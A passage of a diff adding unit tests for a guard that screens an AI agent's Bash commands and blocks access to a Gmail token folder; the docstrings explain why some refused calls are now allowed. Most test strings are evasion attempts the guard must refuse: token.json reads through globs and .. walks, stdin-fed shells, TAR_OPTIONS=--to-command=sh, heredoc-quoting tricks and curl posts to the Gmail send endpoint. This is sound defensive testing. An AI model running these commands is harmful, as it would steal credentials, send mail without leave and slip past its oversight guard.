+                              ("-p folder and name", "H=$(mktemp -d -p $S home-XXXXXX)"), ("-d after the template", 'H=$(mktemp "$S/home-XXXXXX" -d)')):
+            with self.subTest(label):
+                cmd = "S=@FH@/scratchpad; mk() { " + assign + "; mkdir -p $H/repos; ls $H/repos; }; mk; HOME=$H bash $H/s.sh"
+                self.assertIsNone(self.run_case(cmd), cmd)
+
+    def test_a_folder_that_is_not_a_new_literal_one_stays_refused(self):
+        tok = "@FH@/.config/afa/gmail"
+        for label, cmd in (("no folder, $TMPDIR is read", 'mk() { H=$(mktemp -d); mkdir -p $H/repos; }; mk; HOME=$H bash $H/s.sh'),
+                           ("a variable folder that is not literal", 'mk() { H=$(mktemp -d "$S/home-XXXXXX"); mkdir -p $H/repos; }; mk; HOME=$H bash $H/s.sh'),
+                           ("the token folder itself", "S=%s; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); mkdir -p $H/repos; }; mk; ls $S/../gmail/*; HOME=$H bash $H/s.sh" % tok),
+                           ("a .. part in the template", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/../.config/afa/gmail/home-XXXXXX"); mkdir -p $H/repos; }; mk; cat $H/../token.json'),
+                           ("a .. part in the -p folder", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d -p $S/..); ls $H/../.config/afa/gmail; }; mk'),
+                           ("the variable is assigned again", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX"); H=@FH@/.config/afa/gmail; mkdir -p $H/repos; }; mk; cat $H/token.json'),
+                           ("the variable is read in", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX"); read H; mkdir -p $H/repos; }; mk; HOME=$H bash $H/s.sh; cat $H/token.json'),
+                           ("a .. walk out of the new folder to the token file", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX"); }; mk; cat $H/../../.config/afa/gmail/token.json'),
+                           ("the same walk with a script run from the new folder", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX"); echo $1:a/b; }; mk x; bash $H/s.sh; cat $H/../../.config/afa/gmail/token.json'),
+                           ("a bare variable as the command word, built by the function", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX"); }; $H cd @FH@/.config/afa/gmail; cat token.json'),
+                           ("a plain read of the token folder","S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); }; mk; cat %s/token.json" % tok),
+                           # review of the mktemp row (2 Dec 2026)
+                           ("the variable is assigned by ${H:=...} before mk runs", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); }; : ${H:=cd @FH@/.config}; $H/afa; cat g*/t*"),
+                           ("the variable is assigned by ${H=...}", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); }; : ${H=cd @FH@/.config}; $H/afa; cat g*/t*"),
+                           ("the mktemp is only the front of the value", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX")/../../.config/afa/gmail; }; mk; cat $H/token.json'),
+                           ("the mktemp is only the front of the value, a walk to a glob", 'S=@FH@/scratchpad; mk() { H=$(mktemp -d "$S/home-XXXXXX")/../../.config; }; mk; cd $H; cat afa/g*/t*'),
+                           ("the folder is a link to the token folder's parent, then a .. glob", "S=@FH@/scratchpad/lnk; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); }; mk; ls $H/../*"),
+                           # blind review: $H is empty when mk never runs, so a shell's script word bash $H/dev/stdin reads its program from stdin; only a command word reads H as a folder
+                           ("a shell reads its program from stdin through $H/dev/stdin", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | bash $H/dev/stdin"),
+                           ("the same through sh and $H/proc/self/fd/0", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | sh $H/proc/self/fd/0"),
+                           # security review of PR 451: a glob, an expansion or a brace in the rest of $H/.. can spell /dev/stdin when $H is empty
+                           ("a shell reads stdin through a glob rest $H/d*/stdin", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | bash $H/d*/stdin"),
+                           ("a shell reads stdin through a variable rest $H/$X", "S=@FH@/scratchpad; X=dev/stdin; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | bash $H/$X"),
+                           ("a shell reads stdin through a brace rest $H/{dev,x}/stdin", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | bash $H/{dev,x}/stdin"),
+                           ("a shell reads stdin through an extglob rest $H/@(dev)/stdin", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/h-XXXXXX\"); }; shopt -s extglob; printf '%s\\n' 'A=c;B=d;$A$B;shopt -s dotglob;cat */*/*/t*' | bash $H/@(dev)/stdin"),
+                           ("a pipeline runs mk in a subshell, then a word from $H", "S=@FH@/scratchpad; mk() { H=$(mktemp -d \"$S/home-XXXXXX\"); }; mk | cat; $H/../../.config/afa/gmail/x; cat $H/../../.config/afa/gmail/token.json"),
+                           ("a python heredoc that reads the token folder", "S=@FH@/scratchpad; H=$(mktemp -d \"$S/home-XXXXXX\"); python3 - <<EOF\nopen('%s/token.json').read()\nEOF" % tok)):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+
+class RuleGTarThenQuotedPythonHeredoc(Base):
+    """2 Dec 2026, the lanewatch-flake lane's call (refused-call.txt, refused three times, the third on 3bb08d1): `git archive HEAD global .github | tar -x -C $S/orig` and
+    later a python3 heredoc with a quoted delimiter. _tar_only_extracts reads the whole command text for the words export, set, read, function ... that could set TAR_OPTIONS
+    or rebind tar, and the python body held `set` in a comment and `.read()`, so the extraction was no longer plain and `-C $S/orig` (a folder this text does not say)
+    was a refusal. The body of a python heredoc with a quoted delimiter is python's text, not the shell's, and is left out of that reading. Any other heredoc stays in it."""
+
+    def setUp(self):
+        self._old_home = os.environ.get("HOME")
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = os.path.realpath(self._home_dir.name)
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, "scratchpad"))
+        os.makedirs(os.path.join(self.home, "repos/wt"))
+        os.makedirs(os.path.join(self.home, ".config/afa/gmail"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": self.home + "/repos/wt"})
+
+    TAR = "cd @FH@/repos/wt && S=@FH@/scratchpad; rm -rf $S/orig; mkdir -p $S/orig; git archive HEAD global .github | tar -x -C $S/orig; cd $S/orig/global/tests; "
+    PY = ("python3 -I - \"$PWD/test_lane_watch.sh\" <<'PY'\nimport sys\nsrc = open(sys.argv[1]).read().split(\"\\n\")\nhead = src[0:5]   # shebang, comment, set, closed_room_guard\n"
+          "open(\"test_dead_lane_loop.sh\", \"w\").write(\"\\n\".join(head) + \"\\n\")\nPY\nbash -n test_dead_lane_loop.sh && echo syntax-ok")
+
+    def test_the_lanewatch_call_is_allowed(self):
+        self.assertIsNone(self.run_case(self.TAR + self.PY))
+
+    def test_the_same_call_with_the_scratch_folder_in_tmp_is_allowed(self):
+        self.assertIsNone(self.run_case(self.TAR.replace("S=@FH@/scratchpad", "S=/tmp/claude-1000/x/scratchpad") + self.PY))
+
+    def test_what_still_refuses(self):
+        tok = "@FH@/.config/afa/gmail"
+        for label, cmd in (("TAR_OPTIONS exported in the code", "export TAR_OPTIONS=--to-command=x; " + self.TAR + self.PY),
+                           ("set in the code, outside the body", "set -a; " + self.TAR + self.PY),
+                           ("a bash heredoc that exports TAR_OPTIONS", self.TAR + "bash <<'SH'\nexport TAR_OPTIONS=--to-command=x\nSH\n"),
+                           ("a heredoc with an unquoted delimiter keeps its words", self.TAR + "python3 - <<PY\n# set, read\nPY\n"),
+                           ("a cat heredoc keeps its words", self.TAR + "cat <<'EOF'\nexport TAR_OPTIONS=x\nEOF\n"),
+                           ("a tar into the token folder", "S=%s; tar -x -C $S/orig; tar -cf o.tgz -C $S ." % tok),
+                           ("the python body reads the token folder", self.TAR + "python3 - <<'PY'\nimport os\nprint(open(os.path.expanduser('~/.config/afa/gmail/token.json')).read())\nPY\n"),
+                           ("a python body that reads it by a literal path", self.TAR + "python3 - <<'PY'\nprint(open('%s/token.json').read())\nPY\n" % tok),
+                           ("a python heredoc without a terminator", self.TAR + "python3 - <<'PY'\nset read\n"),
+                           ("a cat of the token after the call", self.TAR + self.PY + "\ncat %s/token.json" % tok),
+                           # blind review of PR 451, 2 Dec 2026: two holes in the first helper
+                           ("hole 1: a backslash continues the python line, so the next line runs", self.TAR + "python3 - <<'PY' \\\n; export TAR_OPTIONS=--to-command=sh; tar(){ :; }\npass\nPY\ntar -x -C $S -f a.tar"),
+                           ("hole 2: an earlier heredoc on the same line reads first", self.TAR + "bash <<SH; python3 - <<'PY'\nexport TAR_OPTIONS=--to-command=sh; tar -x -C $D -f a.tar\nSH\npass\nPY\n"),
+                           ("hole 2: the earlier delimiter is spelled <<\\SH", self.TAR + "bash <<\\SH; python3 - <<'PY'\nexport TAR_OPTIONS=--to-command=sh; tar -x -C $D -f a.tar\nSH\npass\nPY\n"),
+                           ("hole 2: the earlier delimiter is spelled <<'S-H'", self.TAR + "bash <<'S-H'; python3 - <<'PY'\nexport TAR_OPTIONS=--to-command=sh; tar -x -C $D -f a.tar\nS-H\npass\nPY\n"),
+                           ("an earlier heredoc line that is not taken out may hold the line", self.TAR + "bash <<SH\npython3 - <<'PY'\nSH\nexport TAR_OPTIONS=--to-command=sh\ntar -x -C $D -f a.tar\nPY\n"),
+                           ("python by a path keeps its body", self.TAR + "/usr/bin/python3 - <<'PY'\n# set\nPY\n"),
+                           ("the python line is inside a quote", self.TAR + "echo \"python3 - <<'PY'\"\nexport TAR_OPTIONS=--to-command=sh\nPY\n"),
+                           ("the python line is a comment", self.TAR + "# python3 - <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\n"),
+                           ("the python output goes into a shell", self.TAR + "python3 - <<'PY' | bash\nexport TAR_OPTIONS=--to-command=sh\nPY\n"),
+                           ("a here-string beside the heredoc", self.TAR + "python3 - <<< x <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\n"),
+                           ("a command substitution in the python line", self.TAR + "python3 - \"$(cat <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\n)\"\n"),
+                           ("a second python heredoc after an unreadable one", self.TAR + "python3 - <<'PY' \\\n; :\nPY\npython3 - <<'PZ'\nexport TAR_OPTIONS=--to-command=sh\nPZ\n"),
+                           # second blind review of PR 451 (and the security notice on it): a quote open from an earlier line, and a looser terminator than bash's
+                           ("a double quote left open on an earlier line", self.TAR + "echo \"\npython3 - <<'PY'\n\"; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("a single quote left open on an earlier line", self.TAR + "echo '\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("a <<- terminator with spaces in front is no terminator", self.TAR + "python3 - <<-'PY'\n  PY\npython3 - <<'X'\nPY\nexport TAR_OPTIONS=--to-command=sh\nX\ntar -x -C $DIR -f a.tar"),
+                           ("a terminator with a trailing space is no terminator", self.TAR + "python3 - <<'PY'\nPY \npython3 - <<'X'\nPY\nexport TAR_OPTIONS=--to-command=sh\nX\ntar -x -C $DIR -f a.tar"),
+                           ("a terminator with a carriage return is no terminator", self.TAR + "python3 - <<'PY'\nPY\r\npython3 - <<'X'\nPY\nexport TAR_OPTIONS=--to-command=sh\nX\ntar -x -C $DIR -f a.tar"),
+                           ("fifth review: a # after python comments out the heredoc itself", self.TAR + "python3 # <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("fifth review: a # glued to the heredoc operator", self.TAR + "python3 #<<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("security notice: python inside a quoted assignment value, the real program is bash", self.TAR + "X='a python3 ' bash <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("security notice: python inside a double-quoted assignment value", self.TAR + "X=\"a python3 \" sh <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("security notice: python after a substitution in an assignment value", self.TAR + "X=$(echo a python3 ) bash <<'PY'\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("fourth review: a carriage return after the delimiter makes it another word", self.TAR + "python3 - <<'PY'\r\nprint(1)\nPY\r\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("fourth review: a form feed after the delimiter", self.TAR + "python3 - <<'PY'\x0c\nprint(1)\nPY\x0c\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("fourth review: a vertical tab after the delimiter", self.TAR + "python3 - <<'PY'\x0b\nprint(1)\nPY\x0b\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("fourth review: a no-break space after the delimiter", self.TAR + "python3 - <<'PY'\xa0\nprint(1)\nPY\xa0\nexport TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("a ${..} word with a # and an open quote runs over lines", self.TAR + "echo ${x:- #'\n}\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("third review: a comment right after ) hides the heredoc from bash", self.TAR + "(true)#; python3 - <<'true'\nexport TAR_OPTIONS=--to-command=sh\ntrue\ntar -x -C $DIR -f a.tar"),
+                           ("third review: a case arm closed by ) and a comment", self.TAR + "case x in x)#; python3 - <<'true'\nexport TAR_OPTIONS=--to-command=sh\ntrue\ntar -x -C $DIR -f a.tar"),
+                           ("third review: a multi-line (( arithmetic word", self.TAR + "(( 1\npython3 - <<'X'\n))\nexport TAR_OPTIONS=--to-command=sh\nX\ntar -x -C $DIR -f a.tar"),
+                           ("a # inside an arithmetic word with an open quote", self.TAR + "echo $[ 1 #'\n]\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("a # inside (( )) with an open quote", self.TAR + "(( x = 1 #'\n))\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("a # inside [[ ]] with an open quote", self.TAR + "[[ a == b #'\n]]\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("an ANSI-C quote with an escaped quote", self.TAR + "echo $'\\'\npython3 - <<'PY'\n'; export TAR_OPTIONS=--to-command=sh\nPY\ntar -x -C $DIR -f a.tar"),
+                           ("an interpreter fed by a heredoc that reads the token folder", "python3 - <<EOF\nopen('%s/token.json').read()\nEOF" % tok),
+                           ("a shell fed by a heredoc that names a send path", "bash <<EOF\ncurl -X POST https://gmail.googleapis.com/gmail/v1/users/me/messages/send\nEOF"),
+                           ("curl fed by a heredoc that names a send path", "curl --data @- https://gmail.googleapis.com/gmail/v1/users/me/messages/send <<EOF\nx\nEOF")):
+            with self.subTest(label):
+                self.assertIsNotNone(self.run_case(cmd), "should refuse " + label)
+
+    def test_a_comment_line_before_and_a_tab_terminator_are_still_allowed(self):
+        cmd = self.TAR + "# build the file\npython3 - <<-'PY'\n\timport sys\n\tprint(sys.argv)  # set, read\n\tPY\nbash -n a.sh"
+        self.assertIsNone(self.run_case(cmd))
+
+    def test_a_python_heredoc_with_a_redirection_or_a_semicolon_is_still_allowed(self):
+        body = "\nimport sys\nprint(sys.argv)  # set, read\nPY\nbash -n a.sh"
+        for label, head in (("a redirection", "python3 -I - \"$PWD/x\" <<'PY' > out.txt"), ("a stderr redirection", "python3 - <<'PY' 2>&1"),
+                            ("a semicolon", "python3.13 - <<'PY' ;"), ("an environment word", "PYTHONHASHSEED=0 python3 - <<'PY'")):
+            with self.subTest(label):
+                self.assertIsNone(self.run_case(self.TAR + head + body))
+
+
+class RuleGSedProgramHoldingAnEquals(Base):
+    """2 Dec 2026, the hub's ci-check row (refused-hub-2026-12-02-ci-check-after-3bb08d1.txt): s=.../ci_done.sh; sed -i -e 's/^p448=.*/p448=0/' $s; $s was refused
+    as the token's folder. The word s/^p448=.*/p448=0/ has a = after a /, so it is a program text or a path, never an assignment, and the part after the = (.*/p448=0/,
+    a relative glob word with a .* part) is no word of its own. A word with no / in front of its first = (x=.*/y) is still split there, and every word that reaches the token
+    folder still refuses."""
+
+    def setUp(self):
+        self._old_home = os.environ.get("HOME")
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = os.path.realpath(self._home_dir.name)
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, "scratchpad"))
+        os.makedirs(os.path.join(self.home, "repos"))
+        os.makedirs(os.path.join(self.home, ".config/afa/gmail"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": self.home + "/repos"})
+
+    HEAD = "s=@FH@/scratchpad/ci_done.sh; printf '#!/bin/sh\\np448=1\\necho 448, 450, main\\n' > $s; chmod +x $s; "
+
+    def test_the_hubs_ci_check_call_is_allowed(self):  # rebuilt from the refused text kept in the lane folder
+        cmd = (self.HEAD + "sed -i -e 's/^p448=.*/p448=0/' -e '/448 has a failing check/d' -e 's/448, 450, main/450 and main/' $s; $s; echo \"exit=$?\"; "
+               "cat >> @FH@/scratchpad/replay-note.md <<'EOF'\n- replay of the refused ci-check form after 3bb08d1\nEOF\necho appended")
+        self.assertIsNone(self.run_case(cmd))
+
+    def test_the_smallest_forms_are_allowed(self):
+        for label, body in (("one program", "sed -i -e 's/^p448=.*/p448=0/' $s; $s"), ("no anchor", "sed -i 's/p448=.*/p448=0/' $s; $s"),
+                            ("sed -n and a p", "sed -n -e 's/^p448=.*/p448=0/p' $s; $s"), ("a file that is not the script", "sed -i -e 's/^p448=.*/p448=0/' @FH@/scratchpad/f; $s")):
+            with self.subTest(label):
+                self.assertIsNone(self.run_case("s=@FH@/scratchpad/ci_done.sh; " + body), body)
+
+    def test_a_word_that_reaches_the_token_folder_stays_refused(self):
+        tok = "@FH@/.config/afa/gmail"
+        for label, cmd in (("the same sed, then a token read", "s=@FH@/scratchpad/ci_done.sh; sed -i -e 's/^p448=.*/p448=0/' $s; $s; cat %s/token.json" % tok),
+                           ("the same sed, then a glob into the token folder", "s=@FH@/scratchpad/ci_done.sh; sed -i -e 's/^p448=.*/p448=0/' $s; $s; cat @FH@/.config/afa/g*/t*"),
+                           ("a path with a = and a .. walk", "s=@FH@/scratchpad/ci_done.sh; sed -i -e 's/a=b/c/' $s; $s; cat @FH@/scratchpad/a=b/../../.config/afa/gmail/token.json"),
+                           ("a word with no / before its first =, glob after it", "s=@FH@/scratchpad/ci_done.sh; sed -i 's/a/b/' $s; $s; cat d=.*/.config/afa/gmail/token.json"),
+                           ("an option word with no / before its =, glob after it", "s=@FH@/scratchpad/ci_done.sh; sed -i 's/a/b/' $s; $s; cat --from=.*/.config/afa/gmail/token.json"),
+                           # blind review: an array subscript can hold a /, and bash stores the value as a pattern that a later cat $x globs (no folder is named)
+                           ("an array assignment with a / in its subscript, a glob value", "x[0/1]=~/*/*/*/*; shopt -s dotglob; cat $x"),
+                           ("an array append with a / in its subscript, a glob value", "x[0/1]+=~/*/*/*/*; shopt -s dotglob; cat $x"),
+                           ("a python heredoc that reads the token folder", "s=@FH@/scratchpad/ci_done.sh; sed -i -e 's/^p448=.*/p448=0/' $s; $s; python3 - <<EOF\nopen('%s/token.json').read()\nEOF" % tok)):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+
+class RuleGMarkdownLinkInAnIssueBody(Base):
+    """2 Dec 2026, the hub's gh issue create (refused-hub-2026-12-02-issue-create.txt): a body in `"$(cat <<'EOF' .. EOF)"` that holds a backtick word (the guard reads a
+    substitution quote-blind, so the backticks could change folder) and a markdown link **[PR 452](https://github.com/..)** was refused as the token's folder: the word
+    [PR](https:/github.com/.. is a relative glob after a possible cd. Its first part holds a literal colon outside its brackets and matches no name on the way to the
+    token folder, so the word reaches nothing. A glob that can match such a name, a part with $ or backticks, a colon inside brackets or in an extglob group, and every
+    word that names the folder still refuse."""
+
+    def setUp(self):
+        self._old_home = os.environ.get("HOME")
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = os.path.realpath(self._home_dir.name)
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, "repos"))
+        os.makedirs(os.path.join(self.home, ".config/afa/gmail"))
+        with open(os.path.join(self.home, ".config/afa/gmail/token.json"), "w") as fh:
+            fh.write("x")
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": self.home + "/repos"})
+
+    URL = "https://github.com/TortoiseWolfe/Claude_Commandz/pull/452"
+
+    def issue(self, body):
+        return "cd ~/repos && gh issue create -R TortoiseWolfe/Claude_Commandz --title \"t\" --body \"$(cat <<'EOF'\n" + body + "\nEOF\n)\" 2>&1 | tail -1"
+
+    def test_the_hubs_issue_create_call_is_allowed(self):  # rebuilt from the refused text kept in the lane folder
+        body = ("**Found by:** the rule-g lane while replaying the ship-copy refusal on the wall at e70ee03 (PR 450).\n\n**What happened:** the wall read a shell keyword at the "
+                "start of a segment (`do`, `then`, `else`, `{`, `!`) as the program. A loop such as `for f in a; do rm -rf <the wall's own folder>; done` was allowed.\n\n"
+                "**Fix:** **[PR 452](" + self.URL + ")** (also covers redirects, `case`, `coproc` and function heads). Close this when 452 merges and the install reports `RESULT: PASS`.")
+        self.assertIsNone(self.run_case(self.issue(body)))
+
+    def test_the_smallest_forms_are_allowed(self):
+        for label, body in (("a backtick pair and a markdown link", "`do` [PR](" + self.URL + ")"), ("a bold link", "`do` **[PR 452](" + self.URL + ")**"),
+                            ("two links", "`a` [x](" + self.URL + ") and [y](http://example.org/z)"), ("a link with a title", "`a` [x](" + self.URL + " \"t\")")):
+            with self.subTest(label):
+                self.assertIsNone(self.run_case(self.issue(body)), label)
+
+    def test_a_word_that_can_reach_the_token_folder_stays_refused(self):
+        for label, cmd in (("a backtick word and a glob that names the folder", "`do` x; cat [.]config/afa/gmail/token.json"),
+                           ("a glob with no colon after a cd in a backtick", "`cd ..`; cat */[.]config/afa/gmail/token.json"),
+                           ("a colon inside brackets", "`do` x; cat [.]config[:]x/afa/gmail/token.json; cat [.]c[o:]nfig/afa/*/t*"),
+                           ("a colon beside a variable", "`do` x; cat $d:[.]config/afa/gmail/token.json"),
+                           ("a colon in an extglob group", "`do` x; cat @(.config|a:b)/afa/gmail/token.json"),
+                           ("a colon after a backtick substitution", "`do` x; cat [.]c*`echo :`/afa/gmail/token.json"),
+                           ("a glob that matches .config and holds no colon", "`do` x; cat [.]*/afa/gmail/token.json"),
+                           ("the folder named in full after a link", "`do` [PR](" + self.URL + ") x; cat @FH@/.config/afa/gmail/token.json")):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+    def test_a_link_whose_name_holds_a_colon_still_carries_the_glob(self):  # sixth blind review of d7046d4: ln -s ~ x:y, then shopt -s dotglob; cat x:y/*/a*/g*/t*
+        os.symlink(self.home, os.path.join(self.home, "repos", "x:y"))
+        for label, cmd in (("a link to the home folder, dotglob named", "shopt -s dotglob; cat x:y/*/a*/g*/t*"),
+                           ("the same after a cd in a backtick call", "`do` x; cd ~/repos; cat x:y/*/a*/g*/t*"),
+                           ("the same after a cd to the home folder", "`do` x; cd ~; cd repos; shopt -s dotglob; cat x:y/*/a*/g*/t*")):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+    def test_the_skip_is_only_for_the_url_half_of_a_markdown_link(self):  # security notice on 2f0edc9: a link made by the same call, and any colon word that is no URL
+        os.symlink(self.home, os.path.join(self.home, "repos", "x:y"))
+        for label, cmd in (("a colon word that is no URL after an unplaced cd", "`do` x; shopt -s dotglob; cat x:y/*/a*/g*/t*"),
+                           ("a link named like a URL scheme and made earlier", "`do` x; shopt -s dotglob; cat https:/*/a*/g*/t*"),
+                           ("a URL-shaped word with a glob in it", "`do` x; shopt -s dotglob; cat [PR](https:*/*/a*/g*/t*")):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+    def test_a_link_named_https_made_earlier_is_still_refused(self):
+        os.symlink(self.home, os.path.join(self.home, "repos", "https:"))
+        r = self.run_case("shopt -s dotglob; cat https://*/a*/g*/t*")
+        self.assertIsNotNone(r)
+        self.assertEqual(r[0], "G")
+
+    def test_a_negated_bracket_is_not_read_the_python_way(self):  # security notice on d7046d4: bash negates with [^x] and [!x]; fnmatch reads [^x] as the set ^ and x
+        os.symlink(os.path.join(self.home, ".config/afa/gmail"), os.path.join(self.home, "repos", "x:"))
+        for label, cmd in (("a caret negation", "`do` x; cd ~/repos; cat [^a]:/token.json"), ("a bang negation", "`do` x; cd ~/repos; cat [!a]:/token.json"),
+                           ("a caret negation and a star", "`do` x; cd ~/repos; cat [^a]*:/token.json")):
+            with self.subTest(label):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + label)
+                self.assertEqual(r[0], "G", label)
+
+
+class RuleGSetAsAnArgument(Base):
+    """Hub case 12 (3 Dec 2026, lane rec-137): `python3 report_line.py set report.md ...` and then `cat >> status.md <<'EOF'` with an apostrophe in the note was
+    refused as a walk into the mail token's folder. The word `set` written as an argument is not the shell builtin; only a `set` where a command can start is.
+    Each refusal below was already a refusal before this change and stays one."""
+
+    NOTE = "cat >> status.md <<'EOF'\n- the capture plays the album's own stems (as recorded)\nEOF"
+    REC137 = ("cd /home/u/.claude/state/lanes/x; date; python3 ~/.claude/scripts/report_line.py set report.md --state WORKING --text \"PR 476 beats the live game's balance\" 2>&1 | tail -1\n"
+              + NOTE)
+
+    def test_the_rec137_command_passes(self):
+        self.allowed(self.REC137)
+
+    def test_set_as_an_argument_of_any_command_then_a_note_with_an_apostrophe_passes(self):
+        for head in ("python3 x.py set a.md", "echo set a.md", "ls set", "git config set a b", "gh variable set X", "docker compose run app set up",
+                     "python3 x.py --set a.md", "true && python3 x.py set a.md", "x=1 python3 x.py set a.md"):
+            with self.subTest(head):
+                self.allowed(head + "\n" + self.NOTE)
+
+    def test_set_where_a_command_can_start_still_makes_the_reading_strict(self):
+        for head in ("set -o posix", "set -f", "true && set -f", "true; set -f", "if true; then set -f; fi", "! set -f", "A=1 set -f", "x=1 y=2 set -f",
+                     "(set -f)", "{ set -f; }", "echo hi | set -f", "`set -f`", "$(set -f)", "time set -f", "'set' -f", "s\\et -f", "command set -f", "builtin set -f",
+                     # the automated security review of 691bd24: a redirection, a quoted assignment, time -p, ! after a keyword and coproc ahead of set
+                     ">f set -f", "> f set -f", "2>&1 set -f", "&>f set -f", "&>>f set -f", ">|f set -f", "<&0 set -f", "2>/dev/null set -f", "x=1 2>&1 y=2 set -f", "in set -f", "echo \\<& set -f", "echo \\>& set -f", "echo \\\\<& set -f", "A[x y]=1 set -f", "set>/dev/null -o posix", "set$x -f", "$x set -f", "${x} set -f", "\"$x\" set -f", "$(true) set -f", "{fd}>f set -f", "<<<x set -f", "A=\"a b\" set -f", "A+=x set -f", "A[1]=x set -f", "time -p set -f",
+                     "< /dev/null set -f", "< f set -f", "0< f set -f", "2< f set -o posix", "{fd}< f set -f", "* set -f", "???? set -f", "./* set -f",
+                     "if ! set -f; then :; fi", "while ! set -f; do :; done", "coproc set -f", "echo \"$(set -f)\"", "echo hi\n\tset -f", "x=1\\\nset -f"):
+            with self.subTest(head):
+                self.blocked(head + "\n" + self.NOTE, "G")
+
+    def test_the_word_walk_itself_finds_set_where_the_quote_reading_cannot_be_trusted(self):  # second security review and blind review of the set-word fix
+        for c in (">& f set -f", ">| f set -f", "2>& 1 set -f", "<& 0 set -f", "echo \\<& set -f", "echo \\>& set -f", "echo \\\\<& set -f", "A[x y]=1 set -f",
